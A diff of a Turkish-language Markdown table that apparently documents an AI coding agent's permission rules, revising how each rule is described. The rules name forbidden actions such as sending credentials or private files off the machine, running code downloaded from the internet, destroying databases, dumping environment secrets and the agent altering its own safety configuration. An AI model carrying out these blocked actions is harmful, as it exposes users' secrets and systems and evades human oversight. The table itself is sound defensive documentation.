-| `credential-exfiltration` | deny | hayır | Sırları veya özel dosyaları makineden gönderme. |
+| `credential-exfiltration` | deny | hayır | Gizli bilgileri veya özel dosyaları makinenin dışında gönderme. |
 | `remote-code-execution` | deny | evet | İnternetten indirilen kodu çalıştırma. |
 | `privilege-escalation` | deny | evet | Yükseltilmiş ayrıcalıklarla çalıştırma. |
-| `database-destruction` | deny | evet | Veritabanı verilerini imha etme veya toplu değiştirme. |
-| `read-outside-workspace` | instruct | evet | Proje dışında dosyaları okuma. |
-| `agent-config-tampering` | deny | hayır | Acentenin kendi güvenlik yapılandırmasını değiştirme. |
-| `system-modification` | instruct | evet | Sistem dışında projeyi değiştirme. |
-| `env-secrets-dump` | instruct | evet | Ortam sırlarını yazdırma. |
-| `external-destructive-action` | deny | evet | Harici bir araç aracılığıyla geri alınamayan bir eylem. |
+| `database-destruction` | deny | evet | Veritabanı verilerini yok etme veya toplu olarak değiştirme. |
+| `read-outside-workspace` | instruct | evet | Proje dışındaki dosyaları okuma. |
+| `agent-config-tampering` | deny | hayır | Aracının kendi güvenlik yapılandırmasını değiştirme. |
+| `system-modification` | instruct | evet | Proje dışında sistemi değiştirme. |
+| `env-secrets-dump` | instruct | evet | Çevre gizli bilgilerini yazdırma. |
+| `external-destructive-action` | deny | evet | Dış araç aracılığıyla geri alınamaz bir eylem. |
 | `external-data-egress` | instruct | evet | Özel verileri harici bir araçla gönderme. |
